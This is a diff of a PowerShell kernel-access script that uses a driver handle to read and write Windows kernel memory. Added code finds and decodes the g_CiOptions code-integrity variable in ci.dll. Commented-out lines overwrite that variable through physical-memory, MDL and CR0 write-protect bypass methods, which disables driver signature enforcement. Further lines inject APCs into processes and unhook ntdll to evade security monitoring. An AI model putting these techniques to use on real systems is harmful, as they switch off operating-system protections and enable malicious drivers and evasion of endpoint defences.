@@ -283,6 +283,21 @@ try {
     $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
     $ntBase = [Int64]$ntMod.ImageBase
 
+    # Resolve-SymbolRva -FunctionName MiAllocateVirtualMemory
+    # Resolve-SymbolName -Rva 6781248
+    # Resolve-StructInfo -TypeName "KTHREAD" | Format-Table -AutoSize 
+
+    # g_CiOptions Value
+    $CiBase = Get-KernelModuleList | ? Name -EQ 'ci.dll' | select -ExpandProperty ImageBase
+    $CiRVA  = Resolve-SymbolRva -BinaryPath "C:\Windows\System32\ci.dll" -FunctionName g_CiOptions
+    $CiVal  = Invoke-VARead -Handle $hFile -VA ($CiBase + $CiRVA) -BlockSize 4
+    $ciRaw = [System.BitConverter]::ToUInt32($CiVal, 0)
+    $matchedFlags = [System.Enum]::GetValues([CodeIntegrityOptions]) | Where-Object {
+        $val = [uint32]$_
+        $val -ne 0 -and (($ciRaw -band $val) -eq $val)
+    }
+    "g_CiOptions Flags: {0}" -f ($(if ($matchedFlags) { $matchedFlags -join ', ' } else { 'None' }))
+
     Get-KernelModuleList | ? Name -Match KernelHelper.sys
     Get-KernelDriverList -Handle $hFile -DriverName KernelHelper.sys
 
@@ -293,7 +308,7 @@ try {
     # Parse-ObjectDirectory -Handle $hFile
 
     # Resolve-SsdtTable -Handle $hFile -Table SSDT |
-    #    Format-Table -Property Index,RVA,PDB,FunctionVA,StackParams,Module,Name,Base,Sub -AutoSize
+    #   Format-Table -Property Index,RVA,PDB,FunctionVA,StackParams,Module,Name,Base,Sub -AutoSize
 
     # Read Firmware tables
     # Format-FirmwareTables -Handle $hFile
@@ -356,18 +371,19 @@ try {
     # Now Read/write VA. ! 
 
     # P/A Write 
-    # $TargetVA = [Int64]-8787192274376
+    # $TargetVA = [Int64]($CiBase + $CiRVA)
     # $Data     = ([Byte[]][System.BitConverter]::GetBytes([Int32]2))
     # $PA       = Resolve-VaToPa -Handle $hFile -Va $TargetVA
     # Write-PhysicalMemory -Handle $hFile -PhysicalAddress $PA -Bytes $Data
 
     # Write Kernel ViaMdl
-    # $TargetVA = [Int64]-8787192274376
-    # Write-KernelViaMdl -Handle $hFile -TargetVA $TargetVA -Data ([Byte[]][System.BitConverter]::GetBytes([Int32]2))
-    # Invoke-VARead -Handle $hFile -VA $TargetVA -BlockSize 4
+    # $TargetVA = [Int64]($CiBase + $CiRVA)
+    # Write-KernelViaMdl -Handle $hFile -TargetVA $TargetVA -Data ([Byte[]][System.BitConverter]::GetBytes([Int32]5))
+    # Write-KernelViaMdlProtect -Handle $hFile -TargetVA $TargetVA -Data ([Byte[]][System.BitConverter]::GetBytes([Int32]3))
+    # Invoke-VARead -Handle $hFile -VA $TargetVA -AsInt
 
     # Write Kernel Via Cr0 Mode
-    # $TargetVA = [Int64]-8787192274376
+    # $TargetVA = [Int64]($CiBase + $CiRVA)
     # Write-KernelViaCr0 -Handle $hFile -TargetVA $TargetVA -Bytes ([Byte[]][System.BitConverter]::GetBytes([Int32]2))
     # Invoke-VARead -Handle $hFile -VA $TargetVA -BlockSize 4
 
@@ -391,6 +407,9 @@ try {
     $Params = $([Int64]$eProc, 0L)
     Inject-ThreadApc -Handle $hFile -ProcessId $ProcID -FunctionVA $FuncVA -Args $Params
     #>
+
+    # Unhook Ntdll calls
+    #Invoke-UnhookProcess -Handle $hFile -ProcessId $PID
 
     # Read process / VA / PA / page-table walk
     # $pt = Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$TargetVA) -ProcessID $PID
